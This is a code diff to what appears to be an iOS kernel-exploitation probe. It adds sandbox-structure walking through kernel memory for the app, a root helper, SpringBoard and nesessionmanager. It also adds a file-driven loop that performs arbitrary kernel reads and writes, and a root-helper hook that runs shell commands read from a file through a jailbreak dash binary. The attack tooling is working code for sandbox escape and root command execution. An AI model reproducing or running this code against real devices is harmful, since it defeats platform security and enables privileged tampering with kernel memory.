@@ -2,6 +2,7 @@
 #import "demo_target.h"
 #import "krw.h"
 #import "krw_private.h"
+#import "krw_util.h"
 #import "remotecall/duo_milestone.h"
 
 #import <mach-o/dyld.h>
@@ -292,6 +293,33 @@ static void ProbeUnpackRcpkg(const char* archivePath, char* report, size_t repor
     }
 }
 
+static void ProbeHelperAppendFile(const char* path, const char* text) {
+    if (!path || !text) return;
+    int fd = open(path, O_WRONLY | O_CREAT | O_APPEND, 0644);
+    if (fd < 0) return;
+    size_t len = strlen(text);
+    size_t done = 0;
+    while (done < len) {
+        ssize_t w = write(fd, text + done, len - done);
+        if (w <= 0) break;
+        done += (size_t)w;
+    }
+    close(fd);
+}
+
+static ssize_t ProbeHelperReadSmallFile(const char* path, char* out, size_t cap) {
+    if (!path || !out || cap == 0) return -1;
+    int fd = open(path, O_RDONLY);
+    if (fd < 0) return -1;
+    ssize_t n = read(fd, out, cap);
+    close(fd);
+    if (n >= 0) {
+        if ((size_t)n < cap) out[n] = '\0';
+        else out[cap - 1] = '\0';
+    }
+    return n;
+}
+
 __attribute__((constructor)) static void ProbeRootHelperConstructor(void) {
     int argc = *_NSGetArgc();
     char** argv = *_NSGetArgv();
@@ -432,6 +460,84 @@ __attribute__((constructor)) static void ProbeRootHelperConstructor(void) {
     os_log(OS_LOG_DEFAULT, "ROOT_HELPER_REPORT %{public}s", report);
     int outfd = open(outputPath, O_WRONLY | O_CREAT | O_TRUNC, 0644);
     if (outfd >= 0) { write(outfd, report, reportLen); close(outfd); }
+
+    char holdFlagPath[1200] = {0};
+    snprintf(holdFlagPath, sizeof(holdFlagPath), "%s/sbx-hold.txt", docsDir);
+    if (access(holdFlagPath, F_OK) == 0) {
+        os_log(OS_LOG_DEFAULT, "ROOT_HELPER_HOLDING pid=%d docs=%{public}s", getpid(), docsDir);
+        char resultPath[1200] = {0};
+        snprintf(resultPath, sizeof(resultPath), "%s/helper-exec-result.txt", docsDir);
+        for (int iter = 0; iter < 2400; ++iter) {
+            char stopPath[1200] = {0};
+            snprintf(stopPath, sizeof(stopPath), "%s/sbx-stop.txt", docsDir);
+            if (access(stopPath, F_OK) == 0) {
+                ProbeHelperAppendFile(resultPath, "HOLD_STOP\n");
+                break;
+            }
+            char goPath[1200] = {0};
+            snprintf(goPath, sizeof(goPath), "%s/sbx-go.txt", docsDir);
+            if (access(goPath, F_OK) == 0) {
+                unlink(goPath);
+                char outPath[1200] = {0}, subReport[4096] = {0};
+                size_t subLen = 0;
+                ProbeHelperAppend(subReport, sizeof(subReport), &subLen, "--- GO %d ---\n", iter);
+                snprintf(outPath, sizeof(outPath), "%s/exec_dash_go.txt", docsDir);
+                char* const dashArgv[] = { "/var/jb/usr/bin/dash", "-c", "id; /var/jb/usr/bin/dpkg --version; /var/jb/usr/bin/apt-get --version", NULL };
+                ProbeExecTest("go-dash", "/var/jb/usr/bin/dash", dashArgv, outPath, subReport, sizeof(subReport), &subLen);
+                char holdSelfPath[1024] = {0};
+                uint32_t holdSelfPathSize = sizeof(holdSelfPath);
+                if (_NSGetExecutablePath(holdSelfPath, &holdSelfPathSize) == 0) {
+                    char* holdSlash = strrchr(holdSelfPath, '/');
+                    if (holdSlash) {
+                        *holdSlash = '\0';
+                        char preExe[1300] = {0}, goDpkg[1300] = {0}, goApt[1300] = {0}, goDashB[1300] = {0};
+                        snprintf(preExe, sizeof(preExe), "%s/dash-pre", holdSelfPath);
+                        snprintf(goDashB, sizeof(goDashB), "%s/dash", holdSelfPath);
+                        snprintf(goDpkg, sizeof(goDpkg), "%s/dpkg", holdSelfPath);
+                        snprintf(goApt, sizeof(goApt), "%s/apt-get", holdSelfPath);
+                        snprintf(outPath, sizeof(outPath), "%s/exec_dashpre_go.txt", docsDir);
+                        char* const preArgv[] = { preExe, "-c", "id", NULL };
+                        ProbeExecTest("go-dashpre", preExe, preArgv, outPath, subReport, sizeof(subReport), &subLen);
+                        snprintf(outPath, sizeof(outPath), "%s/exec_dashbundle_go.txt", docsDir);
+                        char* const bundleDashArgv[] = { goDashB, "-c", "id", NULL };
+                        ProbeExecTest("go-dashbundle", goDashB, bundleDashArgv, outPath, subReport, sizeof(subReport), &subLen);
+                        snprintf(outPath, sizeof(outPath), "%s/exec_dpkgbundle_go.txt", docsDir);
+                        char* const bundleDpkgArgv[] = { goDpkg, "--version", NULL };
+                        ProbeExecTest("go-dpkgbundle", goDpkg, bundleDpkgArgv, outPath, subReport, sizeof(subReport), &subLen);
+                        snprintf(outPath, sizeof(outPath), "%s/exec_aptbundle_go.txt", docsDir);
+                        char* const bundleAptArgv[] = { goApt, "--version", NULL };
+                        ProbeExecTest("go-aptbundle", goApt, bundleAptArgv, outPath, subReport, sizeof(subReport), &subLen);
+                    }
+                }
+                snprintf(outPath, sizeof(outPath), "%s/exec_id_go.txt", docsDir);
+                char* const idArgv[] = { "/var/jb/usr/bin/id", NULL };
+                ProbeExecTest("go-id", "/var/jb/usr/bin/id", idArgv, outPath, subReport, sizeof(subReport), &subLen);
+                ProbeHelperAppendFile(resultPath, subReport);
+            }
+            char cmdPath[1200] = {0};
+            snprintf(cmdPath, sizeof(cmdPath), "%s/sbx-shell-cmd.txt", docsDir);
+            if (access(cmdPath, F_OK) == 0) {
+                char cmd[2048] = {0};
+                ssize_t cmdLen = ProbeHelperReadSmallFile(cmdPath, cmd, sizeof(cmd) - 1);
+                unlink(cmdPath);
+                if (cmdLen > 0) {
+                    while (cmdLen > 0 && (cmd[cmdLen - 1] == '\n' || cmd[cmdLen - 1] == '\r' || cmd[cmdLen - 1] == ' ')) cmd[--cmdLen] = '\0';
+                    char outPath[1200] = {0}, subReport[4096] = {0};
+                    size_t subLen = 0;
+                    ProbeHelperAppend(subReport, sizeof(subReport), &subLen, "--- SHELL %d: %s ---\n", iter, cmd);
+                    snprintf(outPath, sizeof(outPath), "%s/sbx-shell-out.txt", docsDir);
+                    char* const shArgv[] = { "/var/jb/usr/bin/dash", "-c", cmd, NULL };
+                    ProbeExecTest("shell", "/var/jb/usr/bin/dash", shArgv, outPath, subReport, sizeof(subReport), &subLen);
+                    char outHead[1500] = {0};
+                    if (ProbeHelperReadSmallFile(outPath, outHead, sizeof(outHead) - 1) > 0) {
+                        ProbeHelperAppend(subReport, sizeof(subReport), &subLen, "out: %s\n", outHead);
+                    }
+                    ProbeHelperAppendFile(resultPath, subReport);
+                }
+            }
+            usleep(100000);
+        }
+    }
     _exit(0);
 }
 
@@ -2271,10 +2377,141 @@ static void ProbeRunNocopy(uint64_t slide, void (^add)(NSString*)) {
     }
 }
 
+static pid_t ProbeFindPidByName(const char* want) {
+    if (!want || !*want) return -1;
+    int mib[4] = { CTL_KERN, KERN_PROC, KERN_PROC_ALL, 0 };
+    size_t size = 0;
+    if (sysctl(mib, 4, NULL, &size, NULL, 0) != 0 || size == 0) return -1;
+    struct kinfo_proc* list = (struct kinfo_proc*)malloc(size);
+    if (!list) return -1;
+    pid_t found = -1;
+    if (sysctl(mib, 4, list, &size, NULL, 0) == 0) {
+        size_t count = size / sizeof(struct kinfo_proc);
+        for (size_t i = 0; i < count; ++i) {
+            if (strncmp(list[i].kp_proc.p_comm, want, sizeof(list[i].kp_proc.p_comm)) == 0) {
+                found = list[i].kp_proc.p_pid;
+                break;
+            }
+        }
+    }
+    free(list);
+    return found;
+}
+
+static void ProbeSbxDump(const char* tag, uint64_t base, size_t bytes, void (^add)(NSString*)) {
+    if (!base) {
+        add([NSString stringWithFormat:@"sbx %s: no base", tag]);
+        return;
+    }
+    uint8_t buf[512];
+    size_t n = bytes > sizeof(buf) ? sizeof(buf) : bytes;
+    int st = krw_kreadbuf(base, buf, n);
+    if (st != KRWStatusOK) {
+        add([NSString stringWithFormat:@"sbx %s: read failed st=%d err=%@", tag, st, krw_last_error()]);
+        return;
+    }
+    for (size_t off = 0; off < n; off += 32) {
+        NSMutableString* line = [NSMutableString stringWithFormat:@"sbx %s+%03zx:", tag, off];
+        size_t end = off + 32 < n ? off + 32 : n;
+        for (size_t i = off; i < end; i += 8) {
+            uint64_t v = 0;
+            memcpy(&v, buf + i, (end - i) >= 8 ? 8 : (end - i));
+            [line appendFormat:@" %016llx", (unsigned long long)v];
+        }
+        add(line);
+    }
+}
+
+static uint64_t ProbeSbxWalk(const char* tag, pid_t pid, uint32_t vaBits, void (^add)(NSString*)) {
+    uint64_t proc = 0;
+    int fst = krw_find_proc((uint32_t)pid, &proc);
+    if (fst != KRWStatusOK || !proc) {
+        add([NSString stringWithFormat:@"sbx %s: pid=%d find_proc failed st=%d err=%@", tag, pid, fst, krw_last_error()]);
+        return 0;
+    }
+    add([NSString stringWithFormat:@"sbx %s: pid=%d proc=0x%llx vaBits=%u", tag, pid, (unsigned long long)proc, vaBits]);
+    ProbeSbxDump("proc", proc, 0x80, add);
+    uint64_t raw = 0;
+    if (!ProbeReadU64(proc + 0x18, &raw)) { add([NSString stringWithFormat:@"sbx %s: proc+0x18 read failed", tag]); return 0; }
+    uint64_t procRO = krw_access_pointer(raw, vaBits);
+    add([NSString stringWithFormat:@"sbx %s: proc+0x18 raw=0x%llx proc_ro=0x%llx", tag, (unsigned long long)raw, (unsigned long long)procRO]);
+    ProbeSbxDump("proc_ro", procRO, 0x80, add);
+    if (!ProbeReadU64(procRO + 0x30, &raw)) { add([NSString stringWithFormat:@"sbx %s: proc_ro+0x30 read failed", tag]); return 0; }
+    uint64_t ucred = krw_access_pointer(raw, vaBits);
+    add([NSString stringWithFormat:@"sbx %s: proc_ro+0x30 raw=0x%llx ucred=0x%llx", tag, (unsigned long long)raw, (unsigned long long)ucred]);
+    ProbeSbxDump("ucred", ucred, 0xa0, add);
+    if (!ProbeReadU64(ucred + 0x78, &raw)) { add([NSString stringWithFormat:@"sbx %s: ucred+0x78 read failed", tag]); return 0; }
+    uint64_t label = krw_access_pointer(raw, vaBits);
+    add([NSString stringWithFormat:@"sbx %s: ucred+0x78 raw=0x%llx label=0x%llx", tag, (unsigned long long)raw, (unsigned long long)label]);
+    ProbeSbxDump("label", label, 0x60, add);
+    if (!ProbeReadU64(label + 0x10, &raw)) { add([NSString stringWithFormat:@"sbx %s: label+0x10 read failed", tag]); return 0; }
+    uint64_t sandbox = krw_access_pointer(raw, vaBits);
+    add([NSString stringWithFormat:@"sbx %s: label+0x10 raw=0x%llx sandbox=0x%llx", tag, (unsigned long long)raw, (unsigned long long)sandbox]);
+    ProbeSbxDump("sandbox", sandbox, 0x100, add);
+    return sandbox;
+}
+
+static void ProbeSbxProcessCommands(NSString* docs, void (^add)(NSString*)) {
+    NSString* writeIn = [docs stringByAppendingPathComponent:@"sbx-write.txt"];
+    if (access(writeIn.fileSystemRepresentation, F_OK) == 0) {
+        NSString* text = [NSString stringWithContentsOfFile:writeIn encoding:NSUTF8StringEncoding error:nil] ?: @"";
+        NSMutableString* out = [NSMutableString string];
+        for (NSString* rawLine in [text componentsSeparatedByCharactersInSet:[NSCharacterSet newlineCharacterSet]]) {
+            NSString* line = [rawLine stringByTrimmingCharactersInSet:[NSCharacterSet whitespaceCharacterSet]];
+            if (!line.length || [line hasPrefix:@"#"]) continue;
+            NSArray<NSString*>* parts = [line componentsSeparatedByCharactersInSet:[NSCharacterSet whitespaceCharacterSet]];
+            NSMutableArray<NSString*>* toks = [NSMutableArray array];
+            for (NSString* p in parts) if (p.length) [toks addObject:p];
+            if (toks.count < 2) { [out appendFormat:@"bad line: %@\n", line]; continue; }
+            uint64_t addr = strtoull(toks[0].UTF8String, NULL, 16);
+            uint64_t val = strtoull(toks[1].UTF8String, NULL, 16);
+            errno = 0;
+            int st = krw_kwrite64(addr, val);
+            uint64_t back = 0;
+            BOOL readOK = ProbeReadU64(addr, &back);
+            [out appendFormat:@"write 0x%llx = 0x%llx -> st=%d readOK=%d back=0x%llx err=%@\n",
+                (unsigned long long)addr, (unsigned long long)val, st, readOK, (unsigned long long)back, krw_last_error()];
+        }
+        unlink(writeIn.fileSystemRepresentation);
+        [[out copy] writeToFile:[docs stringByAppendingPathComponent:@"sbx-write-result.txt"] atomically:YES encoding:NSUTF8StringEncoding error:nil];
+        add([@"sbx: processed write commands: " stringByAppendingString:out]);
+    }
+    NSString* readIn = [docs stringByAppendingPathComponent:@"sbx-read.txt"];
+    if (access(readIn.fileSystemRepresentation, F_OK) == 0) {
+        NSString* text = [NSString stringWithContentsOfFile:readIn encoding:NSUTF8StringEncoding error:nil] ?: @"";
+        NSMutableString* out = [NSMutableString string];
+        for (NSString* rawLine in [text componentsSeparatedByCharactersInSet:[NSCharacterSet newlineCharacterSet]]) {
+            NSString* line = [rawLine stringByTrimmingCharactersInSet:[NSCharacterSet whitespaceCharacterSet]];
+            if (!line.length || [line hasPrefix:@"#"]) continue;
+            NSArray<NSString*>* parts = [line componentsSeparatedByCharactersInSet:[NSCharacterSet whitespaceCharacterSet]];
+            NSMutableArray<NSString*>* toks = [NSMutableArray array];
+            for (NSString* p in parts) if (p.length) [toks addObject:p];
+            if (toks.count < 2) { [out appendFormat:@"bad line: %@\n", line]; continue; }
+            uint64_t addr = strtoull(toks[0].UTF8String, NULL, 16);
+            unsigned long len = strtoul(toks[1].UTF8String, NULL, 0);
+            if (len > 256) len = 256;
+            uint8_t buf[256] = {0};
+            int st = krw_kreadbuf(addr, buf, len);
+            [out appendFormat:@"read 0x%llx len=%lu -> st=%d err=%@\n", (unsigned long long)addr, len, st, krw_last_error()];
+            if (st == KRWStatusOK) {
+                for (unsigned long off = 0; off < len; off += 16) {
+                    [out appendFormat:@"%016llx:", (unsigned long long)(addr + off)];
+                    for (unsigned long i = off; i < off + 16 && i < len; ++i) [out appendFormat:@" %02x", buf[i]];
+                    [out appendString:@"\n"];
+                }
+            }
+        }
+        unlink(readIn.fileSystemRepresentation);
+        [[out copy] writeToFile:[docs stringByAppendingPathComponent:@"sbx-read-result.txt"] atomically:YES encoding:NSUTF8StringEncoding error:nil];
+        add([@"sbx: processed read commands"]);
+    }
+}
+
 void ProbeRun(NSString* mode, void (^completion)(BOOL, NSString*)) {
     void (^finish)(BOOL, NSString*) = [completion copy];
     NSString* probeMode = [mode copy] ?: @"full";
-    BOOL doAGX = ![probeMode isEqualToString:@"sptm"];
+    BOOL doSbx = [probeMode isEqualToString:@"sbx"];
+    BOOL doAGX = ![probeMode isEqualToString:@"sptm"] && !doSbx;
     BOOL doSPTM = [probeMode isEqualToString:@"full"] || [probeMode isEqualToString:@"sptm"];
     BOOL doMetal = [probeMode isEqualToString:@"full"] || [probeMode isEqualToString:@"metal"];
     BOOL doStorm = [probeMode isEqualToString:@"full"] || [probeMode isEqualToString:@"churn"];
@@ -2292,7 +2529,7 @@ void ProbeRun(NSString* mode, void (^completion)(BOOL, NSString*)) {
     BOOL doReclaim = [probeMode isEqualToString:@"reclaim"];
     BOOL doPte = [probeMode isEqualToString:@"pte"];
     BOOL doNocopy = [probeMode isEqualToString:@"nocopy"];
-    BOOL doRoot = [probeMode isEqualToString:@"root"];
+    BOOL doRoot = [probeMode isEqualToString:@"root"] || doSbx;
     dispatch_async(dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
       ProbeReportReset();
       NSMutableArray<NSString*>* lines = [NSMutableArray array];
@@ -2353,6 +2590,41 @@ void ProbeRun(NSString* mode, void (^completion)(BOOL, NSString*)) {
             return;
           }
         }
+      }
+      if (doSbx) {
+        NSString* docs = NSSearchPathForDirectoriesInDomains(NSDocumentDirectory, NSUserDomainMask, YES).firstObject;
+        NSString* helperStatusPath = [docs stringByAppendingPathComponent:@"helper-status.txt"];
+        NSString* helperStatus = [NSString stringWithContentsOfFile:helperStatusPath encoding:NSUTF8StringEncoding error:nil] ?: @"";
+        int helperPid = 0;
+        NSRange pidRange = [helperStatus rangeOfString:@"pid="];
+        if (pidRange.location != NSNotFound) {
+            helperPid = atoi(helperStatus.UTF8String + pidRange.location + pidRange.length);
+        }
+        uint32_t vaBits = ((info.kernelBase >> 40) == UINT64_C(0xffffff)) ? 39 : 42;
+        add([NSString stringWithFormat:@"sbx: start vaBits=%u helperPid=%d selfPid=%d", vaBits, helperPid, getpid()]);
+        if (helperPid > 0) ProbeSbxWalk("helper", (pid_t)helperPid, vaBits, add);
+        ProbeSbxWalk("self", getpid(), vaBits, add);
+        pid_t sbPid = ProbeFindPidByName("SpringBoard");
+        add([NSString stringWithFormat:@"sbx: SpringBoard pid=%d", sbPid]);
+        if (sbPid > 0) ProbeSbxWalk("SpringBoard", sbPid, vaBits, add);
+        pid_t nesPid = ProbeFindPidByName("nesessionmanager");
+        add([NSString stringWithFormat:@"sbx: nesessionmanager pid=%d", nesPid]);
+        if (nesPid > 0) ProbeSbxWalk("nesessionmanager", nesPid, vaBits, add);
+        NSString* readyPath = [docs stringByAppendingPathComponent:@"sbx-interactive-status.txt"];
+        [@"READY\n" writeToFile:readyPath atomically:YES encoding:NSUTF8StringEncoding error:nil];
+        add(@"sbx: interactive READY");
+        for (int iter = 0; iter < 900; ++iter) {
+            NSString* exitPath = [docs stringByAppendingPathComponent:@"sbx-exit.txt"];
+            if (access(exitPath.fileSystemRepresentation, F_OK) == 0) {
+                add(@"sbx: exit requested");
+                break;
+            }
+            ProbeSbxProcessCommands(docs, add);
+            usleep(200000);
+        }
+        NSString* stopPath = [docs stringByAppendingPathComponent:@"sbx-stop.txt"];
+        [@"stop\n" writeToFile:stopPath atomically:YES encoding:NSUTF8StringEncoding error:nil];
+        add(@"sbx: stop signaled");
       }
       if (doAGX) {
         add(ProbeRead(@"agx-uat-flag(0xdb98c0)", kProbeAGXFlag, info.kernelSlide, 8));
